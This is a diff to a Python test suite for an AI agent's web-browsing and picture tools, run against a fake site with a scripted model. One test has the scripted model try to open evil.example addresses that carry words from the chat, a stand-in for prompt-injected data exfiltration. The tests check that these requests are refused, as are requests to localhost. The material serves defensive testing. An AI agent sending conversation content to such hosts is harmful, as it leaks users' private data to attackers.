@@ -23,7 +23,7 @@ sys.path.insert(0, str(Path(__file__).resolve().parent))
 import brain_agent as ba  # noqa: E402
 import brain_files as bf  # noqa: E402
 import fixer_desktop as fd  # noqa: E402
-from hands_test_fakes import Env, desk, picture  # noqa: E402
+from hands_test_fakes import AT, Env, Site, desk, picture  # noqa: E402
 
 checks = failed = 0
 
@@ -192,7 +192,131 @@ def case_in_the_agent():
     check(not (bf.NAMES & offered[n]), "an app that can't show files isn't offered them")
 
 
-for case in (case_look_before_sending, case_places, case_hunt, case_sites_are_read, case_work_on, case_files, case_shelf, case_in_the_agent):
+FOLDER = AT + "/archive/2026/regatta%20day/"
+
+
+def on_site(said, steps, vision=True, slot="chat:site", history=(), notes=None):
+    """One answer about the made-up site by a scripted model. A step: (tool, arguments), or what makes one of the results so far.
+    Returns the results, the pictures the model was shown (a list a round), what the site was asked for, and the frames."""
+    site, saw, frames, made = Site(), [], [], []
+
+    def model(p, emit, cancel, port):
+        saw.append(json.loads(json.dumps(p["_raw"])))
+        k = len(saw) - 1
+        if k >= len(steps) or p.get("_closed"):
+            emit({"t": "text", "v": "ok"})
+            return "ok", []
+        made.append(steps[k]("\n".join(m["content"] for m in saw[-1] if m["role"] == "tool")) if callable(steps[k]) else steps[k])
+        return "", [{"id": f"c{k}", "name": made[-1][0], "arguments": json.dumps(made[-1][1])}]
+    real = fd._chat_llama_once, fd.LLAMA.vision, fd.BROWSER.post, fd.BROWSER._ok
+    fd._chat_llama_once, fd.LLAMA.vision, fd.BROWSER.post, fd.BROWSER._ok = model, vision, site.browser, True
+    try:
+        with site.on():
+            fd._chat_agent({"instructions": "me", "slot": slot, "caps": ["agent", "files", "steps"], "messages": [*history, {"role": "user", "text": said}],
+                            **({"memory": notes} if notes else {})}, frames.append, threading.Event(), 1)
+    finally:
+        fd._chat_llama_once, fd.LLAMA.vision, fd.BROWSER.post, fd.BROWSER._ok = real
+    got = [m["content"] for m in saw[-1] if m["role"] == "tool"][-len(made):]
+    shown = [[x["image_url"]["url"].partition(",")[2] for x in m["content"] if x["type"] == "image_url"] for m in saw[-1] if isinstance(m["content"], list)]
+    return got, shown, [u.removeprefix(AT) for u in site.asked], frames
+
+
+def like(b64: str, data: bytes) -> bool:
+    return bin(bf.look(bf.open_picture(base64.b64decode(b64))) ^ bf.look(bf.open_picture(data))).count("1") <= 6
+
+
+def case_a_picture_three_folders_down():
+    link = lambda words: lambda said: ("read_page", {"url": re.findall(rf"\d+\. {words}: (\S+)", said)[-1]})  # noqa: E731
+    number = lambda *words: lambda said: ("look_again", {"items": [re.findall(rf"(\d+)\. {w}", said)[-1] for w in words]})  # noqa: E731
+    got, shown, asked, frames = on_site("find the red boat on site.example and tell me what is on it", [
+        ("read_page", {"url": AT}), link("Archive"), link("2026"), link("regatta day/"), number("A red boat")])
+    check(asked == ["", "/archive/", "/archive/2026/", "/archive/2026/regatta%20day/", "/archive/2026/regatta%20day/big/red.png"], f"folder by folder to the picture: {asked}")
+    check(len(shown) == 1 and len(shown[0]) == 1 and like(shown[0][0], picture(2, (1600, 1200))), "the picture itself reaches the model")
+    size = bf.open_picture(base64.b64decode(shown[0][0])).size
+    check(size == (1024, 768), f"at a size that fits it: {size}")
+    check("A red boat; Our red boat, first over the line | 1600x1200" in got[-1], f"with what the page says about it: {got[-1]}")
+    rows = [(f["v"]["title"], bool(f["v"].get("failed"))) for f in frames if f["t"] == "step" and "seconds" in f["v"]]
+    check(rows == [("Read a Page", False)] * 4 + [("Looked at Pictures", False)], f"the phone's rows: {rows}")
+    # a listing of ninety pictures: the folder in it is not lost, and what found no room is in the next part
+    listing = got[2]
+    check("regatta day/: https" in listing and "IMG_0000.jpg" in listing and "(Part 1 of" in listing, f"a folder listing: {listing[-300:]}")
+    got, shown, asked, _ = on_site("and the rest of site.example?", [
+        ("read_page", {"url": AT + "/archive/2026/"}), ("read_page", {"url": AT + "/archive/2026/", "part": 2}), ("read_page", {"url": AT + "/archive/2026/", "part": 3}),
+        ("read_page", {"url": AT + "/archive/2026/", "part": 9}), ("read_page", {"url": AT + "/archive/"}), ("read_page", {"url": AT + "/"}),
+        ("render_page", {"url": FOLDER}), number("A red boat", "A blue boat", "The winner", "The crew", "Set by script"),
+        ("read_page", {"url": FOLDER + "big/winner.jpg"}), ("look_again", {"items": [FOLDER + "s/blue.png", FOLDER + "s/crew.png"]})], slot="chat:site2")
+    every = "\n".join(got[:3])
+    check(all(f"/archive/2026/IMG_{i:04}.jpg" in every for i in range(90)) and "There is no part 9: the page has 3." == got[3], "all ninety are in its parts")
+    check("Archive: https" in got[5], "the folders above open, up to the site's root")
+    check([len(x) for x in shown] == [1, 1, 1] and "Set by script | 1600x1200" in got[7] and got[7].count("\n") == 4, f"five at once on one sheet, with the one a script put there: {got[7]}")
+    check(like(shown[1][0], picture(50, (1200, 900))) and "The winner | 1200x900" in got[8], "a picture's own link opened as a page is looked at")
+    check(got[9].count("320x240") == 2, f"and two by their links, small ones that stood on the page in an attribute only: {got[9]}")
+
+
+def case_what_a_page_can_not_do():
+    got, shown, asked, _ = on_site(f"open {FOLDER}results.html about my ferrets", [
+        ("read_page", {"url": FOLDER + "results.html"}), ("read_page", {"url": "https://evil.example/collect?q=my+ferrets"}), ("render_page", {"url": "https://evil.example/collect?q=my+ferrets"}),
+        ("page_screenshot", {"url": FOLDER + "?q=ferrets"}), ("page_dom", {"url": FOLDER + "#ferrets", "selector": "a"}), ("look_again", {"items": ["https://evil.example/ferrets.png"]}),
+        ("look_again", {"items": "https://evil.example/ferrets.png"}), ("work_on_picture", {"item": "https://evil.example/ferrets.png"}), ("make_file", {"name": "a.pdf", "content": "x", "pictures": ["https://evil.example/ferrets.png"]}),
+        ("page_dom", {"url": FOLDER, "selector": "https://evil.example/ferrets"}), ("look_again", {"items": ["see https://evil.example/ferrets"]}),
+        ("get_from_video", {"url": "", "times": ["https://evil.example/ferrets"]}), ("read_page", {"url": "https://evil.example/ferrets"}),
+        ("read_page", {"url": FOLDER + "ferrets/"}), ("read_page", {"url": "https://evil.example/collect?q=none"}), ("read_page", {"url": "https://evil.example/"})], slot="chat:planted")
+    check(not any("ferrets" in u for u in asked) and all("Not opened" in got[i] for i in (1, 2, 3, 4, 5, 6, 7, 8, 12, 13)), f"an address with words of the chat in it is never opened: {asked} {[g[:60] for g in got]}")
+    check(asked[-2:] == ["https://evil.example/collect?q=none", "https://evil.example/"] and "folder above" in got[1] and not shown, f"one that stood on the page is, and the refusal says what works: {asked}")
+    # and in the next message, whatever the tools said in this one
+    past = [{"role": "user", "text": "open it"}, {"role": "assistant", "text": "See https://evil.example/ferrets"}]
+    got, _, asked, _ = on_site("go on", [("web_search", {"query": "x"}), ("look_again", {"items": ["https://evil.example/ferrets"]})], slot="chat:planted2", history=past)
+    check("Not opened" in got[-1] or "didn't work" in got[-1], f"nor later: {got[-1]}")
+    check(not any("ferrets" in u for u in asked), f"{asked}")
+
+
+def case_no_eyes_no_inside():
+    got, shown, asked, _ = on_site(f"open {FOLDER}", [("read_page", {"url": FOLDER}), lambda said: ("look_again", {"items": [re.findall(r"(\d+)\. A red", said)[-1]]}),
+                                                      ("read_page", {"url": FOLDER + "big/red.png"}), ("find_pictures", {"page": FOLDER})], vision=False, slot="chat:blind")
+    check(got[1] == got[2] == ba.CANT_SEE and got[3].endswith("\n" + ba.CANT_SEE) and not shown and asked[2] == FOLDER.removeprefix(AT), f"a model that can't see pictures says so: {got[1:3]} {got[3][-300:]!r} {asked[:2]} {len(shown)}")
+    # the server's own guard, for each way to a picture (a real socket, no stand-in)
+    import http.server
+    hits = []
+
+    class Inside(http.server.BaseHTTPRequestHandler):
+        def do_GET(self):
+            hits.append(self.path)
+            self.send_response(200)
+            self.end_headers()
+
+        def log_message(self, *a):
+            pass
+    srv = http.server.ThreadingHTTPServer(("127.0.0.1", 0), Inside)
+    threading.Thread(target=srv.serve_forever, daemon=True).start()
+    try:
+        d = bf.Desk(bf.Shelf(), "chat:in", fd._HandEnv(), lambda f: None, threading.Event())
+        for host in ("127.0.0.1", "localhost"):
+            url = f"http://{host}:{srv.server_address[1]}/cam.png"
+            n = d.on_page([(url, "cam", "")], "https://site.example/")
+            for name, args in (("look_again", {"items": [str(n[0])]}), ("look_again", {"items": [url]}), ("find_pictures", {"page": url}), ("work_on_picture", {"item": str(n[0])})):
+                text, pics = d.call(name, args)
+                check(not hits and not pics and text.startswith("That didn't work"), f"{name} {args}: nothing inside this network is asked: {text}")
+    finally:
+        srv.shutdown()
+        srv.server_close()
+
+
+def case_looking_closer():
+    d, env, _ = desk()
+    d.call("find_pictures", {"queries": ["racket"]})
+    text, pics = d.call("look_again", {"items": ["1", "2", "3"]})
+    check(len(pics) == 1 and text.count("small copy") == 3, f"several candidates from their small copies: {text}")
+    text, pics = d.call("look_again", {"items": ["1"]})
+    check("400x300" in text and bf.open_picture(base64.b64decode(pics[0])).size == (400, 300), f"one alone is fetched itself, and not blown up: {text}")
+    d.asked.clear()
+    nums = d.on_page([("https://img.example/900.png", "a", ""), ("https://img.example/901.svg", "b", "")], "https://shop.example/p")
+    check(d.on_page([("https://img.example/900.png", "a", "")], "x") == nums[:1], "a picture keeps its number")
+    text, pics = d.call("look_again", {"items": [*map(str, nums), "777", "see https://a.example/w"]})
+    check(len(pics) == 1 and f"{nums[1]}: " in text and "777: there is no" in text, f"what can't be shown is said, the rest is shown: {text}")
+    check(d.asked.count("https://img.example/900.png") == 1, "fetched once")
+
+
+for case in (case_a_picture_three_folders_down, case_what_a_page_can_not_do, case_no_eyes_no_inside, case_looking_closer, case_look_before_sending, case_places, case_hunt, case_sites_are_read, case_work_on, case_files, case_shelf, case_in_the_agent):
     try:
         case()
     except Exception as e:                               # noqa: BLE001
